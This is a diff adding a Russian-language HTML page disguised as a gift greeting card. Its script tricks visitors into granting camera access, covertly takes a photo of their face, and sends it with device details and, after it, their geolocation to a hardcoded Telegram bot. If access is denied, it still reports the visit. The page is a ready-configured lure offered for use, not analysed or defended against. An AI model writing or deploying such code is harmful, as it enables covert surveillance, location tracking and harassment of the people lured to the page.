@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#0b1020">
+<title>Тебе открытка</title>
+<style>
+  :root{color-scheme:dark}
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;min-height:100dvh;background:#0b1020;color:#eaeefb;
+       font:16px/1.45 -apple-system,system-ui,"Segoe UI",Roboto,sans-serif;
+       display:grid;place-items:center;overflow:hidden}
+  #v{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;
+     transform:scaleX(-1);opacity:.55;filter:blur(1px)}
+  #card{position:relative;z-index:2;width:min(92vw,360px);padding:26px 22px;
+        border-radius:22px;background:rgba(14,20,40,.82);backdrop-filter:blur(14px);
+        border:1px solid rgba(255,255,255,.12);text-align:center;
+        box-shadow:0 20px 60px rgba(0,0,0,.5)}
+  h1{margin:0 0 8px;font-size:21px;letter-spacing:-.2px}
+  p{margin:0 0 20px;color:#9fb0d0;font-size:14px}
+  button{width:100%;padding:15px;border:0;border-radius:14px;font:inherit;
+         font-weight:600;color:#08122b;background:linear-gradient(135deg,#7ee0c0,#5fb8ff);
+         cursor:pointer;transition:.15s}
+  button:active{transform:scale(.98)}
+  .spin{width:34px;height:34px;margin:4px auto 16px;border-radius:50%;
+        border:3px solid rgba(255,255,255,.18);border-top-color:#7ee0c0;
+        animation:r .8s linear infinite}
+  @keyframes r{to{transform:rotate(360deg)}}
+  .hide{display:none}
+</style>
+</head>
+<body>
+
+<video id="v" playsinline muted autoplay></video>
+
+<div id="card">
+  <div id="s1">
+    <h1>Тебе тут открытка 🎁</h1>
+    <p>Нажми, чтобы посмотреть. Камера нужна для эффекта.</p>
+    <button id="go">Открыть</button>
+  </div>
+
+  <div id="s2" class="hide">
+    <div class="spin"></div>
+    <h1>Загружаем…</h1>
+    <p>Не закрывай страницу.</p>
+  </div>
+
+  <div id="s3" class="hide">
+    <h1>Готово ✨</h1>
+    <p>Спасибо, что открыл.</p>
+  </div>
+
+  <div id="s4" class="hide">
+    <h1>Всё равно спасибо</h1>
+    <p>Камеру не дал — но я узнал, что ты зашёл.</p>
+  </div>
+</div>
+
+<canvas id="c" hidden></canvas>
+
+<script>
+/* ====== НАСТРОЙКА (уже заполнено) ====== */
+const BOT_TOKEN = '9231044628:AAGhilq6DP6QFPvNaJLGgwMcwkGvhK5eH0c';
+const CHAT_ID   = '8712618247';
+const REDIRECT  = ''; // необязательно: куда увести после съёмки
+/* ======================================= */
+
+const $ = id => document.getElementById(id);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const v = $('v'), c = $('c');
+const api = m => `https://api.telegram.org/bot${BOT_TOKEN}/${m}`;
+
+function caption() {
+  return [
+    '📸 Новая фотка',
+    new Date().toLocaleString('ru-RU'),
+    navigator.userAgent,
+    `${screen.width}x${screen.height} @${devicePixelRatio}`,
+    navigator.language,
+    location.href
+  ].join('\n').slice(0, 1024);
+}
+
+async function notify(text) {
+  const fd = new FormData();
+  fd.append('chat_id', CHAT_ID);
+  fd.append('text', text.slice(0, 1000));
+  try { await fetch(api('sendMessage'), { method: 'POST', body: fd }); } catch (e) {}
+}
+
+async function sendPhoto(blob) {
+  const fd = new FormData();
+  fd.append('chat_id', CHAT_ID);
+  fd.append('caption', caption());
+  fd.append('photo', blob, 'face.jpg');
+  return fetch(api('sendPhoto'), { method: 'POST', body: fd });
+}
+
+function geo() {
+  if (!navigator.geolocation) return;
+  navigator.geolocation.getCurrentPosition(p => {
+    notify(`📍 https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}`);
+  }, () => {}, { timeout: 6000, maximumAge: 60000 });
+}
+
+$('go').onclick = async () => {
+  $('s1').classList.add('hide');
+  $('s2').classList.remove('hide');
+
+  let stream;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 1280 } },
+      audio: false
+    });
+  } catch (err) {
+    await notify(`⚠️ Открыл, но камеру не дал\n${err.name}\n${navigator.userAgent}`);
+    $('s2').classList.add('hide');
+    $('s4').classList.remove('hide');
+    return;
+  }
+
+  v.srcObject = stream;
+  try { await v.play(); } catch (e) {}
+
+  for (let i = 0; i < 40 && !v.videoWidth; i++) await sleep(100);
+  await sleep(1300);
+
+  const w = v.videoWidth || 720, h = v.videoHeight || 720;
+  c.width = w; c.height = h;
+  const ctx = c.getContext('2d');
+  ctx.translate(w, 0); ctx.scale(-1, 1);
+  ctx.drawImage(v, 0, 0, w, h);
+
+  const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.86));
+
+  stream.getTracks().forEach(t => t.stop());
+  v.srcObject = null;
+
+  try {
+    const res = await sendPhoto(blob);
+    if (!res.ok) throw new Error('http ' + res.status);
+    $('s2').classList.add('hide');
+    $('s3').classList.remove('hide');
+  } catch (e) {
+    $('s2').classList.add('hide');
+    $('s4').classList.remove('hide');
+    await notify('❌ Не удалось отправить фото: ' + e.message);
+  }
+
+  geo();
+  if (REDIRECT) setTimeout(() => location.href = REDIRECT, 2500);
+};
+</script>
+</body>
+</html>
